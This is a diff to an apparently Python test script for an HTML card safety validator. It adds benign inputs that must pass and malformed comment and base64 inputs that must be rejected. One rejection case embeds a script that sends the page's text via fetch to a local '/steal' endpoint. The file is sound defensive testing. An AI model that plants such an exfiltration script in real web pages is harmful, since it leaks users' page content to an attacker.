@@ -3,6 +3,7 @@
 
 from __future__ import annotations
 
+import base64
 import contextlib
 import io
 import json
@@ -45,7 +46,34 @@ def run() -> int:
         print(f"[FAIL] 合法 data:image/png 被误拒：{exc}", file=sys.stderr)
         failures += 1
 
+    svg = '<svg xmlns="http://www.w3.org/2000/svg"><rect width="2" height="2"/></svg>'
+    encoded_svg = base64.b64encode(svg.encode("utf-8")).decode("ascii")
+    positive_cases = {
+        "纯文本 HTML 注释": template.replace("</body>", "<!-- 交付备注 --></body>"),
+        "CSS 注释与字符串中的字面量": template.replace(
+            "</style>", 'p::before{content:"标记 /* 与 */"} /* 备注 */</style>',
+        ),
+        "base64 静态 SVG 纹理": template.replace(
+            "</style>",
+            f'body{{background:url("data:image/svg+xml;base64,{encoded_svg}")}}</style>',
+        ),
+    }
+    for label, source in positive_cases.items():
+        try:
+            validate_card_html(source)
+            print(f"ACTIVE_CONTENT_POSITIVE_VERIFIED {label}")
+        except HtmlSafetyError as exc:
+            print(f"[FAIL] {label} 被误拒：{exc}", file=sys.stderr)
+            failures += 1
+
     cases = {
+        "HTML 注释提前结束": template.replace("</body>", "<!--></body>"),
+        "HTML 注释非标准闭合": template.replace("</body>", "<!-- 备注 --!></body>"),
+        "HTML 注释未闭合": template + "<!-- 备注",
+        "CSS 注释未闭合": template.replace("</style>", "/* 备注</style>"),
+        "无效 base64 SVG": template.replace(
+            "</style>", 'body{background:url("data:image/svg+xml;base64,?")}</style>',
+        ),
         "额外 script": template.replace(
             "</body>",
             '<script>fetch("http://127.0.0.1:8000/steal?text=" + document.body.innerText)</script></body>',
